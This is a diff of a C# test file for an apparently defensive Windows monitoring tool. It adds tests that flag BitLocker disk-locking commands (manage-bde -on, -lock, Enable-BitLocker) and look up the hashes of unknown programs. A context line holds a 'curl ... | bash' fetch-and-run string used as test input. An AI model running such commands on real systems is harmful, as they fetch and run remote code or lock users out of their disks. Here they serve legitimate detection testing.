@@ -1535,6 +1535,72 @@ try
         Start(e, b, inner, $"\"{inner}\" -c \"curl http://203.0.113.6/other.sh | bash\"");
         Check("another dangerous command inside it is its own signal", count("command", Severity.Red) == 2);
     });
+    // --- A disk locked with Windows' own tool ---
+    foreach (var bad in new[] { "manage-bde -on C: -RecoveryPassword", "\"C:\\Windows\\System32\\manage-bde.exe\" -protectors -delete D:", "manage-bde.exe -lock D: -ForceDismount", "cmd /c manage-bde -protectors -add C: -pw",
+                 "manage-bde /changepassword D:", "powershell Enable-BitLocker -MountPoint C: -PasswordProtector", "powershell -c \"(Get-WmiObject Win32_EncryptableVolume).ProtectKeyWithPassphrase('a','b')\"" })
+        Check($"locks a disk: {bad}", Rules.DangerousCommand(bad) is { Sev: Severity.Red } d && Rules.Advice(d.Text).Todo.Contains("BitLocker"));
+    foreach (var fine in new[] { "manage-bde -status D:", "manage-bde -protectors -get C:", "manage-bde -unlock D: -pw", "powershell Get-BitLockerVolume", "manage-bde -protectors -get C: | find \"-add\"", "notepad C:\\notes\\manage-bde.txt" })
+        Check($"only asks: {fine}", Rules.DangerousCommand(fine) == null);
+    With((e, count) =>
+    {
+        var tool = Start(e, 0, @"C:\Apps\strange.exe");
+        Start(e, tool, @"C:\Windows\System32\manage-bde.exe", "manage-bde -status C:");
+        Check("asking about BitLocker is no signal", count("command", Severity.Red) == 0);
+        Start(e, tool, @"C:\Windows\System32\manage-bde.exe", "manage-bde -on C: -pw");
+        Check("locking is a red one, and says who did it", count("command", Severity.Red) == 1 && ((string)last!["what"]!).Contains("strange.exe") && ((string)last["todo"]!).Contains("BitLocker"));
+        Check("other dangerous commands keep their own advice", !Rules.Advice("something else").Todo.Contains("BitLocker"));
+    });
+
+    // --- An unknown program is looked up when it first starts (nobody is really asked here) ---
+    {
+        using var store = new Store(Path.Combine(temp, "firststart.db"));
+        var config = new Config { LearningDays = 0 };
+        var bus = new SignalBus(store, () => config);
+        var asked = new System.Collections.Concurrent.ConcurrentQueue<string>();
+        var real = FileCheck.Ask;
+        var offline = false;
+        string Exe(string name) { var f = Path.Combine(temp, name); File.WriteAllText(f, "not signed " + name); return f; }
+        string Sha(string f) => Convert.ToHexString(System.Security.Cryptography.SHA256.HashData(File.ReadAllBytes(f))).ToLowerInvariant();
+        var (clean, harmful, old) = (Exe("clean.exe"), Exe("harmful.exe"), Exe("old.exe"));
+        var harmfulSha = Sha(harmful);
+        FileCheck.Ask = (sha, _) =>
+        {
+            asked.Enqueue(sha);
+            if (offline) throw new HttpRequestException("offline");
+            return (System.Net.HttpStatusCode.OK, "{\"data\":{\"attributes\":{\"last_analysis_stats\":{\"malicious\":" + (sha == harmfulSha ? 40 : 0) + ",\"suspicious\":0,\"harmless\":0,\"undetected\":30}}}}");
+        };
+        bool Soon(Func<bool> what) { for (var i = 0; i < 100 && !what(); i++) Thread.Sleep(50); return what(); }
+        try
+        {
+            FileCheck.Start(bus);
+            using var look = new Inspector(bus);
+            Proc P(string f) => new() { Pid = 7, Image = f };
+            look.Started(P(clean), baseline: false);
+            Soon(() => store.GetProgram(clean) != null);
+            Check("without a key nobody is asked", asked.IsEmpty && FileCheck.Known(store, clean) == null);
+            FileCheck.SetKey(new string('a', 64));
+            look.Started(P(old), baseline: true);
+            look.Started(P(harmful), baseline: false);
+            Check("a harmful one is a red signal at its first start", Soon(() => store.Signals(0, 0, 9, 0, true).Any(s => (string)s["kind"]! == "known-bad-file" && (long)s["severity"]! == 2)));
+            Check("one that was already running is not new", !asked.Contains(Sha(old)));
+            FileCheck.Later(clean, null, start: true);
+            Check("a clean one is only noted", Soon(() => FileCheck.Known(store, clean) != null) && store.Signals(0, 0, 9, 0, true).Count == 1);
+            File.AppendAllText(clean, "changed");
+            Check("a changed file has no old answer", FileCheck.Known(store, clean) == null);
+            offline = true;
+            FileCheck.Later(old, null, start: true);
+            Check("without internet it is asked", Soon(() => asked.Contains(Sha(old))));
+            Thread.Sleep(200);
+            offline = false;
+            FileCheck.Later(old, null);
+            Check("and asked again at the next occasion", Soon(() => FileCheck.Known(store, old) != null));
+            store.Clean(DateTime.Now);
+            var stays = FileCheck.Known(store, old) != null;
+            store.Clean(DateTime.Now.AddDays(91));
+            Check("old answers go with the old records", stays && FileCheck.Known(store, old) == null);
+        }
+        finally { FileCheck.SetKey(null); FileCheck.Ask = real; }
+    }
     Check("in quotes too", Rules.HiddenCommand($"pwsh -ec \"{hidden}\"")?.StartsWith("Write-Output") == true);
     Check("under another name too", Rules.HiddenCommand($"renamed.exe -ec {hidden}")?.StartsWith("Write-Output") == true);
     Check("grep -e LongWord is not a hidden command", Rules.HiddenCommand("grep -e SomeVeryLongSearchWord12 file.txt") == null);
